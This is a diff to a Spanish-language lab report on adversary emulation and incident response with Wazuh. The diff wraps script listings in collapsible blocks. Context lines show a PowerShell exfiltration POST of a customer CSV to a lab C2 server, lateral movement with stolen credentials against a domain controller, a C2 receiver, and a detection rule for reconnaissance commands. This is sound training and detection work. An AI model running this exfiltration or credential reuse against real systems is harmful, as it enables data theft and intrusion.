@@ -569,6 +569,12 @@ Todos los scripts se han escrito a medida para este trabajo. Las **claves API** 
  Ejecutar como Administrador SOLO en la VM del lab aislado (10.10.10.0/24).
  Uso: .\deploy-victima.ps1 -WazuhManager 10.10.10.20
 #>
+```
+
+<details>
+<summary>Ver el resto del código</summary>
+
+```powershell
 param(
     [string]$WazuhManager = "10.10.10.20",
     [string]$WorkDir      = "C:\Lab",
@@ -635,6 +641,8 @@ $bloque = @"
 Write-Host "[+] Victima lista. Verifica en Wazuh que PC-RRHH-01 aparece como Activo." -ForegroundColor Green
 ```
 
+</details>
+
 ### `emular-ataque.ps1`
 
 *Emulación del adversario: reconocimiento → acceso → beacon → exfiltración.*
@@ -646,6 +654,12 @@ Write-Host "[+] Victima lista. Verifica en Wazuh que PC-RRHH-01 aparece como Act
  beacon y exfiltracion) con comandos legitimos de Windows: NO es malware.
  Ejecutar como Administrador. C2 = Kali 10.10.10.100 (c2-server.py en :8000).
 #>
+```
+
+<details>
+<summary>Ver el resto del código</summary>
+
+```powershell
 param([string]$C2 = "10.10.10.100")
 
 # Lab aislado: salida directa (sin proxy/WPAD) para que beacon y exfil lleguen al C2.
@@ -670,6 +684,8 @@ Invoke-WebRequest "http://$C2:8000/exfil_clientes.csv" -Method POST -InFile $csv
 Write-Host "[+] Emulacion completada. Revisa las alertas en Wazuh." -ForegroundColor Green
 ```
 
+</details>
+
 ### `movimiento-lateral.ps1`
 
 *Movimiento lateral: uso de credenciales robadas contra el DC (T1078/T1021.002).*
@@ -682,6 +698,12 @@ Write-Host "[+] Emulacion completada. Revisa las alertas en Wazuh." -ForegroundC
  Nativo de Windows (net use/view), NO malware. MITRE T1078 + T1021.002.
  Uso: .\movimiento-lateral.ps1 -DC 10.10.10.10
 #>
+```
+
+<details>
+<summary>Ver el resto del código</summary>
+
+```powershell
 param(
     [string]$DC       = "10.10.10.10",
     [string]$Usuario  = "NEXORA\rrhh.ana",
@@ -702,6 +724,8 @@ else { Write-Host "    [i] ACCESO DENEGADO a C$ (esperado: rrhh.ana no es admin)
 net use "\\$DC\IPC$" /delete 2>$null
 Write-Host "[+] Hecho. En el DC: evento 4624 (tipo 3) de rrhh.ana desde 10.10.10.50." -ForegroundColor Green
 ```
+
+</details>
 
 ### `c2-server.py`
 
@@ -729,6 +753,12 @@ USO (en el atacante, Kali 10.10.10.100):
     python3 c2-server.py 8000
 Los ficheros recibidos se guardan en ./recibidos/ y el log en ./c2.log
 """
+```
+
+<details>
+<summary>Ver el resto del código</summary>
+
+```python
 import sys, os, datetime
 from http.server import BaseHTTPRequestHandler, HTTPServer
 
@@ -782,6 +812,8 @@ if __name__ == "__main__":
         print("\n[*] C2 detenido.")
 ```
 
+</details>
+
 ### `respuesta-aislar.ps1`
 
 *Respuesta: evidencia volátil → bloqueo → aislamiento → sellado SHA-256.*
@@ -793,6 +825,12 @@ if __name__ == "__main__":
  Ejecutar como Administrador y en consola LOCAL (el aislamiento corta la red).
  Uso: .\respuesta-aislar.ps1 -IPAtacante 10.10.10.100
 #>
+```
+
+<details>
+<summary>Ver el resto del código</summary>
+
+```powershell
 param(
     [string]$IPAtacante = "10.10.10.100",
     [string]$CarpetaEvidencias = "C:\Evidencias_Incidente"
@@ -831,6 +869,8 @@ Get-ChildItem $dir -File | Where { $_.Name -ne "SHA256SUMS.txt" } | ForEach-Obje
 Write-Host "[+] Evidencia sellada en: $dir" -ForegroundColor Green
 ```
 
+</details>
+
 ### `generar-iocs.py`
 
 *Calcula los hashes SHA-256 de las evidencias y genera la tabla de IOCs.*
@@ -855,6 +895,12 @@ USO:
     python3 generar-iocs.py /ruta/a/evidencias
     python3 generar-iocs.py .            (carpeta actual)
 """
+```
+
+<details>
+<summary>Ver el resto del código</summary>
+
+```python
 import sys, os, hashlib, csv, datetime
 
 
@@ -916,6 +962,8 @@ if __name__ == "__main__":
     main()
 ```
 
+</details>
+
 ### `cadena-custodia.py`
 
 *Cadena de custodia por ruta absoluta, con sellado del propio libro.*
@@ -944,6 +992,12 @@ USO:
     python3 cadena-custodia.py sello               # el LIBRO no ha cambiado
     python3 cadena-custodia.py list
 """
+```
+
+<details>
+<summary>Ver el resto del código</summary>
+
+```python
 import sys
 import os
 import hashlib
@@ -1072,6 +1126,8 @@ if __name__ == "__main__":
     main()
 ```
 
+</details>
+
 ### `analizar-conexiones.py`
 
 *Analiza el log del C2, valida el destino y suma los bytes exfiltrados.*
@@ -1099,6 +1155,12 @@ USO:
     python3 analizar-conexiones.py c2.log --atacante 10.10.10.100
     python3 analizar-conexiones.py c2.log --atacante 10.10.10.100 --destino 10.10.10.100
 """
+```
+
+<details>
+<summary>Ver el resto del código</summary>
+
+```python
 import sys
 import re
 from collections import Counter
@@ -1189,6 +1251,8 @@ if __name__ == "__main__":
     main()
 ```
 
+</details>
+
 ### `osint-lookup.py`
 
 *Reputación OSINT de IP, dominio o hash (VirusTotal + AbuseIPDB).*
@@ -1214,6 +1278,12 @@ Claves API (gratuitas): ponlas como variables de entorno o aqui abajo.
     export VT_API_KEY="tu_clave_virustotal"
     export ABUSEIPDB_API_KEY="tu_clave_abuseipdb"
 """
+```
+
+<details>
+<summary>Ver el resto del código</summary>
+
+```python
 import sys, os, re, json
 import urllib.request, urllib.error
 
@@ -1292,6 +1362,8 @@ def main():
 if __name__ == "__main__":
     main()
 ```
+
+</details>
 
 ### Salidas reales de la ejecución (`salidas-scripts.txt`)
 
@@ -1440,6 +1512,12 @@ Se editan en `/var/ossec/etc/rules/local_rules.xml` del gestor. Combinadas con l
   <rule id="100200" level="10">
     <if_group>sysmon_event1</if_group>
     <field name="win.eventdata.commandLine" type="pcre2">(?i)(whoami|net user|net group|net share|systeminfo)</field>
+```
+
+<details>
+<summary>Ver el resto del código</summary>
+
+```xml
     <description>NEXORA: Comando de reconocimiento ejecutado</description>
     <mitre><id>T1033</id><id>T1087</id></mitre>
   </rule>
@@ -1479,6 +1557,8 @@ Se editan en `/var/ossec/etc/rules/local_rules.xml` del gestor. Combinadas con l
 
 </group>
 ```
+
+</details>
 
 ## 3. Aplicar los cambios
 
